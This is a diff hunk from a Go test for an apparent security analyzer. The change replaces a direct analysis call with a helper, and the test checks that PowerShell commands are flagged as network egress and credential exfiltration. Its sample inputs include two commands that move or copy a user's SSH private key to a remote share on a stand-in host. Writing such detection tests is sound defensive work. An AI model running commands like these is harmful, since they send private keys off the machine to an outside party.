@@ -120,7 +120,7 @@ func TestRemoteWriteIsEgress(t *testing.T) {
 		`Move-Item C:\Users\a\.ssh\id_rsa \\e.test\share\x`,
 		`Copy-Item C:\Users\a\.ssh\id_rsa \\e.test\share\x`,
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		mustEffect(t, rep, engine.KindNetEgress, "e.test", src)
 		if exfilPairs(rep) == 0 {
 			t.Errorf("%q: credential copied to a share produced no exfiltration pair (effects=%v)", src, rep.Effects)
